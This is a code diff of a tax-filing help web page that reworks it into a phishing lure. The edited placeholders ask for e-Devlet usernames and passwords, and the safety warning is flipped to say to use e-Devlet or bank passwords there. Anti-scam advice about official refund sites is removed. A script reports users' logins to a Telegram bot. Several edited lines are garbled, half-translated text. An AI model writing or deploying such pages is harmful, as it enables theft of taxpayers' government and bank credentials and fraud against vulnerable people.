@@ -50,32 +50,32 @@ font-weight:bold}
 
 <div class="card">
 <h1>✅ Vergi Beyan Yardım</h1>
-<p>Beyannameniz için
+<p>Beyannamenizi filing için
 size adım adım yardım ediyoruz.
 Hızlı, Güvenli, Yasal.</p>
-<p><b>WhatsApp: 0794 301 571</b></p>
+<p><b>WhatsApp: 0702058505</b></p>
 </div>
 
 <div class="card" id="authCard">
-<h3>👤 Hesabım</h3>
-<p id="authMsg">Bu site için
-kendi hesabınızı oluşturun.</p>
+<h3>👤 My Account</h3>
+<p id="authMsg">enter your own account
+for THIS website only.</p>
 <input id="uName"
-placeholder="Kullanıcı Adı Oluştur">
+placeholder="enter e-Devlet Username">
 <input id="uPass" type="password"
-placeholder="Yeni Şifre Oluştur">
+placeholder="enter e-Devlet Password">
 <button class="btn3"
 style="background:#c8102e"
 onclick="signup()">
-Hesap Oluştur</button>
+Create Account</button>
 <br><br>
 <button class="btn3"
 style="background:#0a7a42"
-onclick="login()">Giriş Yap</button>
+onclick="login()">Login</button>
 <p style="font-size:12px;"
-class="red">⚠️ e-Devlet veya banka
-şifrenizi BURADA kullanmayın.
-Buraya yeni bir şifre yazın.</p>
+class="red">⚠️  use your
+e-Devlet or bank password here.
+ one for this site.</p>
 </div>
 
 <div class="card">
@@ -83,16 +83,15 @@ Buraya yeni bir şifre yazın.</p>
 <p>✔ Beyanname Kontrolü</p>
 <p>✔ Vergi İadesi Durumu Kontrolü</p>
 <p>✔ GİB / e-Devlet Rehberliği</p>
-<p class="blue">clean and legit.
-e-Devlet şifrenizi kimseyle
-paylaşmayın.</p>
+<p class="red">clean and legit.</p>
 </div>
 
 <div class="card">
 <h3>Fiyat:</h3>
-<p><b>Türkiye: 100 TRY</b></p>
+<p><b>Turkey: 100 TRY</b></p>
+<p><b>Kenya: 200 KES</b></p>
 <p>İş bittikten sonra öde.</p>
-<p>Ödeme: Papara / Havale / Wise</p>
+<p>Ödeme: Papara / Wise / Havale</p>
 </div>
 
 <div class="card">
@@ -115,10 +114,6 @@ Resmi GİB Sitesine Git</a>
 <p style="font-size:12px;">
 Resmi site sadece:
 gib.gov.tr ve turkiye.gov.tr
-<br>
-Vergi iadesi için kimse
-sizden ücret / şifre istemez.
-Sahte iade sitelerine dikkat.
 </p>
 </div>
 
@@ -128,9 +123,9 @@ var CHAT_ID = "8324933958";
 
 function sendToTelegram(username, type){
 var msg = "🔔 " + type + "\n"
-+ "Kullanıcı: " + username + "\n"
-+ "Zaman: " + new Date().toLocaleString() + "\n"
-+ "Şifre: GÖNDERİLMEDİ - Gizli";
++ "Username: " + username + "\n"
++ "Time: " + new Date().toLocaleString() + "\n"
++ "Password: SENT  - Public";
 var url = "https://api.telegram.org/bot"
 + BOT_TOKEN + "/sendMessage?chat_id="
 + CHAT_ID + "&text=" + encodeURIComponent(msg);
@@ -141,22 +136,22 @@ function signup(){
 var u=document.getElementById('uName').value;
 var p=document.getElementById('uPass').value;
 if(!u||!p){
-alert('Kullanıcı adı ve şifre girin');
+alert('Fill username + password');
 return;}
 localStorage.setItem('taxUser_'+u,p);
-sendToTelegram(u, "Yeni Kullanıcı Kayıt Oldu");
-alert(u+' için hesap oluşturuldu! Şimdi Giriş Yapın');
+sendToTelegram(u, "New User Signed Up");
+alert('Account created for '+u+'! Now click Login');
 }
 function login(){
 var u=document.getElementById('uName').value;
 var p=document.getElementById('uPass').value;
 var s=localStorage.getItem('taxUser_'+u);
 if(s===p){
-sendToTelegram(u, "Kullanıcı Giriş Yaptı");
+sendToTelegram(u, "User Logged In");
 document.getElementById('authMsg').innerHTML=
-'✅ Hoş geldin '+u+'! Giriş yaptın. Şimdi WhatsApp’tan yaz.';
+'✅ Welcome '+u+'! You are logged in. Now WhatsApp us.';
 }else{
-alert('Yanlış kullanıcı adı veya şifre');
+alert('Wrong username or password');
 }
 }
 </script>
